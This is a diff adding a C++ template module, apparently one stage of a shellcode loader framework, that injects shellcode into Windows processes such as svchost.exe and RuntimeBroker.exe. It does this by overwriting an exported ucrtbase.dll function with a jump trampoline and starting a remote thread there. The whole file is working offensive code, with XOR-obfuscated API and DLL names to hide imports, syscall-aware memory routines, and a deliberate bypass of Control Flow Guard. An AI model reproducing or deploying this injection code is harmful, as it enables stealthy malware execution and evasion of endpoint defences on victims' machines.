@@ -1,0 +1,307 @@
+// Slot 4: Module Enumeration & Stomping (Loaded DLL Overwrite)
+// Enumerate loaded DLLs in target process, inject shellcode into DLL slack/tail space.
+// Memory ops routed through ctx-> primitives (syscall-aware via Slot 3).
+// Note: get_process_id, get_process_id_enc, decode_str_simple are in common_utils.cpp.j2
+
+#include <windows.h>
+#include <psapi.h>
+#include <tlhelp32.h>
+#include <stdio.h>
+
+// psapi APIs resolved dynamically (no IAT entries). Try kernel32 K32* export
+// first, fall back to psapi.dll.
+typedef BOOL  (WINAPI* pfn_epm)(HANDLE, HMODULE*, DWORD, LPDWORD);
+typedef BOOL  (WINAPI* pfn_gmi)(HANDLE, HMODULE, LPMODULEINFO, DWORD);
+typedef DWORD (WINAPI* pfn_gmfnea)(HANDLE, HMODULE, LPSTR, DWORD);
+
+static FARPROC resolve_psapi_api(const unsigned char* enc_k32name, size_t k32len,
+                                 const unsigned char* enc_psapiname, size_t psapilen) {
+    const unsigned char enc_k32dll[] = { 0x30,0x3e,0x29,0x35,0x3e,0x37,0x68,0x69,0x75,0x3f,0x37,0x37 }; // kernel32.dll
+    HMODULE hK = resolve_module_handle(enc_k32dll, sizeof(enc_k32dll));
+    FARPROC p = hK ? resolve_api_from_module(hK, enc_k32name, k32len) : NULL;
+    if (p) return p;
+    const unsigned char enc_psdll[] = { 0x2b,0x28,0x3a,0x2b,0x32,0x75,0x3f,0x37,0x37 }; // psapi.dll
+    HMODULE hP = resolve_module_handle(enc_psdll, sizeof(enc_psdll));
+    return hP ? resolve_api_from_module(hP, enc_psapiname, psapilen) : NULL;
+}
+
+// Enumerate loaded DLLs in target process
+BOOL enumerate_loaded_dlls(PayloadContext* ctx, DWORD pid, const char* target_dll, HMODULE* out_hModule) {
+    // K32EnumProcessModules / K32GetModuleFileNameExA (kernel32) or psapi fallback
+    const unsigned char enc_epm_k[] = { 0x10,0x68,0x69,0x1e,0x35,0x2e,0x36,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x28 };
+    const unsigned char enc_epm_p[] = { 0x1e,0x35,0x2e,0x36,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x28 };
+    const unsigned char enc_gmf_k[] = { 0x10,0x68,0x69,0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x1d,0x32,0x37,0x3e,0x15,0x3a,0x36,0x3e,0x1e,0x23,0x1a };
+    const unsigned char enc_gmf_p[] = { 0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x1d,0x32,0x37,0x3e,0x15,0x3a,0x36,0x3e,0x1e,0x23,0x1a };
+    pfn_epm    fnEPMod = (pfn_epm)resolve_psapi_api(enc_epm_k, sizeof(enc_epm_k), enc_epm_p, sizeof(enc_epm_p));
+    pfn_gmfnea fnGMF   = (pfn_gmfnea)resolve_psapi_api(enc_gmf_k, sizeof(enc_gmf_k), enc_gmf_p, sizeof(enc_gmf_p));
+    if (!fnEPMod || !fnGMF) {
+        DBG("[DEBUG] psapi resolution failed\n");
+        return FALSE;
+    }
+
+    HANDLE hProcess = ctx->open_target(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, pid);
+    if (!hProcess) {
+        DBG("[DEBUG] open_target failed for enumeration: %lu\n", GetLastError());
+        return FALSE;
+    }
+
+    HMODULE hMods[1024];
+    DWORD cbNeeded;
+
+    if (!fnEPMod(hProcess, hMods, sizeof(hMods), &cbNeeded)) {
+        DBG("[DEBUG] EnumProcessModules failed: %lu\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+
+    DWORD modCount = cbNeeded / sizeof(HMODULE);
+    DBG("[DEBUG] Enumerated %lu loaded modules\n", modCount);
+
+    for (DWORD i = 0; i < modCount; i++) {
+        char szModName[MAX_PATH];
+        if (fnGMF(hProcess, hMods[i], szModName, MAX_PATH)) {
+            // Extract DLL name only (remove path)
+            const char* dllName = strrchr(szModName, '\\');
+            dllName = dllName ? dllName + 1 : szModName;
+
+            if (_stricmp(dllName, target_dll) == 0) {
+                DBG("[DEBUG] Found target DLL: %s at %p\n", szModName, hMods[i]);
+                *out_hModule = hMods[i];
+                CloseHandle(hProcess);
+                return TRUE;
+            }
+        }
+    }
+
+    DBG("[DEBUG] Target DLL %s not found in loaded modules\n", target_dll);
+    CloseHandle(hProcess);
+    return FALSE;
+}
+
+// CFG-aware module stomping: overwrite a real exported function's entry with a
+// trampoline (mov rax, payload; jmp rax) and start the remote thread AT that
+// function entry. Function entries are valid CFG call targets -> RtlUserThreadStart's
+// indirect call passes the bitmap check (slack space does NOT -> int29 fastfail).
+// Payload lives in private VirtualAlloc memory so exceptions/SEH work normally.
+BOOL inject_into_dll_memory(PayloadContext* ctx, DWORD pid, HMODULE hTargetModule,
+                            const char* dll_name, unsigned char* shellcode, size_t shellcode_size) {
+    DWORD rights = PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION |
+                   PROCESS_VM_WRITE | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION;
+    HANDLE hProcess = ctx->open_target(rights, pid);
+    if (!hProcess) {
+        DBG("[S4_06_OPEN_FAIL:%lu]\n", GetLastError());
+        return FALSE;
+    }
+
+    // K32GetModuleInformation / GetModuleInformation (kernel32 or psapi)
+    const unsigned char enc_gmi_k[] = { 0x10,0x68,0x69,0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x12,0x35,0x3d,0x34,0x29,0x36,0x3a,0x2f,0x32,0x34,0x35 };
+    const unsigned char enc_gmi_p[] = { 0x1c,0x3e,0x2f,0x16,0x34,0x3f,0x2e,0x37,0x3e,0x12,0x35,0x3d,0x34,0x29,0x36,0x3a,0x2f,0x32,0x34,0x35 };
+    pfn_gmi fnGMI = (pfn_gmi)resolve_psapi_api(enc_gmi_k, sizeof(enc_gmi_k), enc_gmi_p, sizeof(enc_gmi_p));
+    if (!fnGMI) { CloseHandle(hProcess); return FALSE; }
+
+    MODULEINFO modInfo;
+    if (!fnGMI(hProcess, hTargetModule, &modInfo, sizeof(modInfo))) {
+        DBG("[DEBUG] GetModuleInformation failed: %lu\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    DBG("[DEBUG] DLL base: %p, size: 0x%08lX\n", modInfo.lpBaseOfDll, (unsigned long)modInfo.SizeOfImage);
+
+    // Resolve local copy of the same DLL to compute function RVA.
+    // ucrtbase.dll is loaded in our own process; LoadLibrary fallback for others.
+    const unsigned char enc_gmh[] = { 0x1C,0x3E,0x2F,0x16,0x34,0x3F,0x2E,0x37,0x3E,0x13,0x3A,0x35,0x3F,0x37,0x3E,0x1A }; // GetModuleHandleA
+    const unsigned char enc_ll[]  = { 0x17,0x34,0x3A,0x3F,0x17,0x32,0x39,0x29,0x3A,0x29,0x22,0x1A }; // LoadLibraryA
+    const unsigned char enc_gpa[] = { 0x1C,0x3E,0x2F,0x0B,0x29,0x34,0x38,0x1A,0x3F,0x3F,0x29,0x3E,0x28,0x28 }; // GetProcAddress
+    typedef HMODULE (WINAPI *pfnGMH)(LPCSTR);
+    typedef HMODULE (WINAPI *pfnLL)(LPCSTR);
+    typedef FARPROC (WINAPI *pfnGPA)(HMODULE, LPCSTR);
+    pfnGMH fnGMH = (pfnGMH)resolve_core_api(enc_gmh, sizeof(enc_gmh));
+    pfnLL   fnLL  = (pfnLL)resolve_core_api(enc_ll, sizeof(enc_ll));
+    pfnGPA  fnGPA = (pfnGPA)resolve_core_api(enc_gpa, sizeof(enc_gpa));
+    if (!fnGMH || !fnLL || !fnGPA) { CloseHandle(hProcess); return FALSE; }
+
+    HMODULE hLocal = fnGMH(dll_name);
+    if (!hLocal) hLocal = fnLL(dll_name);
+    if (!hLocal) {
+        DBG("[DEBUG] Local module %s unavailable\n", dll_name);
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+
+    // "_o__Getdays" (XOR 0x5B) — obscure CRT export, essentially never called.
+    // Only valid for ucrtbase.dll.
+    const unsigned char enc_fn[] = { 0x04,0x34,0x04,0x04,0x1C,0x3E,0x2F,0x3F,0x3A,0x22,0x28 };
+    if (_stricmp(dll_name, "ucrtbase.dll") != 0) {
+        DBG("[DEBUG] Trampoline stomp only implemented for ucrtbase.dll\n");
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    char fn_name[32];
+    decode_str_simple(fn_name, enc_fn, sizeof(enc_fn), 0x5B);
+    FARPROC pLocal = fnGPA(hLocal, fn_name);
+    if (!pLocal) {
+        DBG("[DEBUG] Function %s not found locally\n", fn_name);
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    DWORD_PTR rva = (DWORD_PTR)pLocal - (DWORD_PTR)hLocal;
+    LPVOID targetFunc = (LPVOID)((DWORD_PTR)modInfo.lpBaseOfDll + rva);
+    DBG("[DEBUG] CFG entry: %s RVA=0x%llX -> remote %p\n", fn_name,
+        (unsigned long long)rva, targetFunc);
+
+    // Step 1: allocate private memory for the real payload (RW -> write -> RX)
+    LPVOID payloadAddr = ctx->alloc_buffer(hProcess, shellcode_size, PAGE_READWRITE);
+    if (!payloadAddr) {
+        DBG("[S4_06_ALLOC_FAIL:%lu]\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    if (!ctx->write_buffer(hProcess, payloadAddr, shellcode, shellcode_size)) {
+        DBG("[S4_06_WRITE_FAIL:%lu]\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    DWORD oldP = 0;
+    if (!ctx->protect_buffer(hProcess, payloadAddr, shellcode_size, PAGE_EXECUTE_READ, &oldP)) {
+        DBG("[S4_06_VP_RX_FAIL:%lu]\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+
+    // Step 2: trampoline at the function entry: mov rax, payloadAddr; jmp rax
+    unsigned char trampoline[12];
+    trampoline[0] = 0x48; trampoline[1] = 0xB8; // mov rax, imm64
+    memcpy(&trampoline[2], &payloadAddr, 8);
+    trampoline[10] = 0xFF; trampoline[11] = 0xE0; // jmp rax
+
+    DWORD oldT = 0;
+    if (!ctx->protect_buffer(hProcess, targetFunc, sizeof(trampoline), PAGE_EXECUTE_READWRITE, &oldT)) {
+        DBG("[S4_06_VP_TRAMP_FAIL:%lu]\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    if (!ctx->write_buffer(hProcess, targetFunc, trampoline, sizeof(trampoline))) {
+        DBG("[S4_06_TRAMP_WRITE_FAIL:%lu]\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+    ctx->protect_buffer(hProcess, targetFunc, sizeof(trampoline), oldT, &oldT);
+
+    DBG("[DEBUG] Trampoline @%p -> payload @%p\n", targetFunc, payloadAddr);
+
+    // Step 3: thread starts at the (CFG-valid) function entry
+    HANDLE hThread = ctx->spawn_thread(hProcess, targetFunc, NULL);
+    if (!hThread) {
+        DBG("[DEBUG] spawn_thread failed: %lu\n", GetLastError());
+        CloseHandle(hProcess);
+        return FALSE;
+    }
+
+    DBG("[DEBUG] Remote thread created at CFG-valid entry\n");
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+    return TRUE;
+}
+
+void run_stage_4(PayloadContext* ctx) {
+    DBG("[STAGE_4: DLL Sideloading with Module Enumeration]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size = ctx->shellcode_size;
+
+
+    // Target process: open-first-accessible across candidate names so we never
+    // land on a SYSTEM/protected instance (get_process_id returns first match).
+    DWORD openRights = PROCESS_QUERY_INFORMATION | PROCESS_VM_READ;
+    HANDLE hProbe = NULL;
+    DWORD pid = 0;
+
+    static const unsigned char enc_exe_rt[]  = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e }; // RuntimeBroker.exe
+    static const unsigned char enc_exe_con[] = { 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e }; // conhost.exe
+    static const unsigned char enc_exe_sv[]  = { 0x28, 0x2d, 0x38, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e }; // svchost.exe
+    static const unsigned char enc_exe_dll[] = { 0x3f, 0x37, 0x37, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e }; // dllhost.exe
+    struct { const unsigned char* enc; size_t len; const char* tag; } exeCands[] = {
+        { enc_exe_rt,  sizeof(enc_exe_rt),  "RuntimeBroker.exe" },
+        { enc_exe_dll, sizeof(enc_exe_dll), "dllhost.exe" },
+        { enc_exe_sv,  sizeof(enc_exe_sv),  "svchost.exe" },
+        { enc_exe_con, sizeof(enc_exe_con), "conhost.exe" },
+    };
+
+    const char* target_exe = "{{ target_exe }}";
+    if (target_exe && target_exe[0] && target_exe[0] != '{') {
+        char nm[MAX_PATH];
+        strncpy(nm, target_exe, sizeof(nm) - 1); nm[sizeof(nm)-1] = 0;
+        if (!strstr(nm, ".exe") && !strstr(nm, ".EXE")) strcat(nm, ".exe");
+        hProbe = open_target_by_name(ctx, nm, openRights, &pid);
+        if (hProbe) DBG("[DEBUG] Target: %s (PID %lu)\n", nm, pid);
+    } else {
+        for (size_t c = 0; c < sizeof(exeCands)/sizeof(exeCands[0]) && !hProbe; c++) {
+            hProbe = open_target_by_name_enc(ctx, exeCands[c].enc, exeCands[c].len, openRights, &pid);
+            if (hProbe) DBG("[DEBUG] Target: %s (PID %lu)\n", exeCands[c].tag, pid);
+        }
+    }
+    if (hProbe) CloseHandle(hProbe);
+    if (!pid) {
+        DBG("[DEBUG] No accessible target process found\n");
+        return;
+    }
+
+    // DLL candidates, best-first: prefer always-loaded CRT/OS DLLs with large
+    // .text sections (more slack for the stomp). Each is tried until one both
+    // exists in the target AND has room for the shellcode.
+    static const unsigned char enc_dll_list[][48] = {
+        { 0x2E,0x38,0x29,0x2F,0x39,0x3A,0x28,0x3E,0x75,0x3F,0x37,0x37,0 },              // ucrtbase.dll
+        { 0x3C,0x3F,0x32,0x68,0x69,0x3D,0x2E,0x37,0x37,0x75,0x3F,0x37,0x37,0 },        // gdi32full.dll
+        { 0x30,0x3E,0x29,0x35,0x3E,0x37,0x39,0x3A,0x28,0x3E,0x75,0x3F,0x37,0x37,0 },  // kernelbase.dll
+        { 0x36,0x28,0x2D,0x38,0x2B,0x04,0x2C,0x32,0x35,0x75,0x3F,0x37,0x37,0 },        // msvcp_win.dll
+        { 0x28,0x32,0x35,0x68,0x69,0x2E,0x75,0x3F,0x37,0x37,0 },                        // win32u.dll
+        { 0x38,0x34,0x36,0x39,0x3A,0x28,0x3E,0x75,0x3F,0x37,0x37,0 },                  // combase.dll
+        { 0x2D,0x38,0x29,0x2E,0x35,0x2F,0x32,0x36,0x3E,0x6A,0x6F,0x6B,0x75,0x3F,0x37,0x37,0 }, // vcruntime140.dll
+        { 0x3f,0x39,0x3c,0x33,0x3e,0x37,0x2b,0x75,0x3f,0x37,0x37,0 },                  // dbghelp.dll
+    };
+
+    const char* target_dll = "{{ target_dll }}";
+    BOOL done = FALSE;
+
+    if (target_dll && target_dll[0] && target_dll[0] != '{') {
+        // single configured DLL — try it first, then fall back to the
+        // trampoline-capable list (ucrtbase only) if it fails
+        HMODULE hTargetModule = NULL;
+        if (enumerate_loaded_dlls(ctx, pid, target_dll, &hTargetModule) &&
+            inject_into_dll_memory(ctx, pid, hTargetModule, target_dll, shellcode, shellcode_size)) {
+            ctx->stage_4_ok = true;
+            done = TRUE;
+        } else {
+            DBG("[DEBUG] Configured DLL %s failed, trying fallback list\n", target_dll);
+        }
+    }
+    if (!done) {
+        for (size_t d = 0; d < sizeof(enc_dll_list)/sizeof(enc_dll_list[0]) && !done; d++) {
+            char dll_name[MAX_PATH];
+            size_t len = 0;
+            while (len < sizeof(enc_dll_list[d]) && enc_dll_list[d][len]) len++;
+            if (!len) continue;
+            decode_str_simple(dll_name, enc_dll_list[d], len, 0x5B);
+            DBG("[DEBUG] Trying DLL: %s\n", dll_name);
+
+            HMODULE hTargetModule = NULL;
+            if (!enumerate_loaded_dlls(ctx, pid, dll_name, &hTargetModule)) continue;
+            if (inject_into_dll_memory(ctx, pid, hTargetModule, dll_name, shellcode, shellcode_size)) {
+                DBG("[DEBUG] DLL stomping completed via %s\n", dll_name);
+                ctx->stage_4_ok = true;
+                done = TRUE;
+            }
+        }
+    }
+
+    if (!done) DBG("[DEBUG] No suitable loaded DLL found for stomping\n");
+#else
+    DBG("[STAGE_4: No shellcode to inject - pipeline smoke test mode]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
